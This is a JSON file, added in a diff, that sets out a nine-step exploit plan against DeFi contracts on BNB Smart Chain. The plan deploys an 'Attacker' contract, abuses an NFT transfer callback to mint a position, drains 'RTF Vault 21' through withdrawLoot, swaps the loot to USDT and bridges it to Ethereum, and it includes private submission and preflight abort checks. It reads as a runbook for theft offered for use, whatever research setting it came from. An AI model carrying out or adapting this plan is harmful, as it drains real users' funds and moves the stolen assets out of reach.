@@ -1,0 +1,17 @@
+{
+  "chain_id": 56,
+  "chain": "BSC",
+  "note": "Dynamic state/signature sequence; forge script generates all calldata and signatures from PRIVATE_KEY env. No fixed pre-signed raw tx is valid across nonces/state. All steps are separate EOA txs; use private submission for critical split/withdraw/exit txs.",
+  "steps": [
+    {"step": 1, "action": "Pancake V2 swapExactETHForTokens BNB->VON and tiny BNB->USDT; Pancake V3 exactInputSingle USDT->RTF (seed)"},
+    {"step": 2, "action": "Approve VaultManager VON/RTF; deploy Attacker; fund Attacker with L VON; approve InvestProvider"},
+    {"step": 3, "action": "DispenserProvider.createNewPool([EOA,VON],[L],sig) => D_T"},
+    {"step": 4, "action": "DispenserProvider.dispenseLock(D_T->InvestProvider build [L,L], sig) => S"},
+    {"step": 5, "action": "DispenserProvider.createNewPool([Attacker,RTF],[1],sig) => D_U=S+1"},
+    {"step": 6, "action": "Attacker.arm(P,L,validUntil,investSig); LockDealNFT.safeTransferFrom(EOA,LDN,S,abi.encode(1e21,EOA)) triggers callback invest and mints P+1 owned by Attacker"},
+    {"step": 7, "action": "Attacker.withdrawLoot(P+1) drains RTF Vault 21 to Attacker; Attacker.sweep(RTF,EOA)"},
+    {"step": 8, "action": "Approve Kyber router and call live Kyber build calldata RTF->USDT (260.15 USDT fork-proven at pin)"},
+    {"step": 9, "action": "Bridge USDT BSC->Ethereum via LiFi Layerswap (quote output 0.16678 ETH for 260.16 USDT)"}
+  ],
+  "preflight_abort": ["wrong chain id", "vault 21 inactive", "L==0", "INV/DISP not approved", "Kyber route unavailable", "sender BNB below bnbIn+0.0003"]
+}
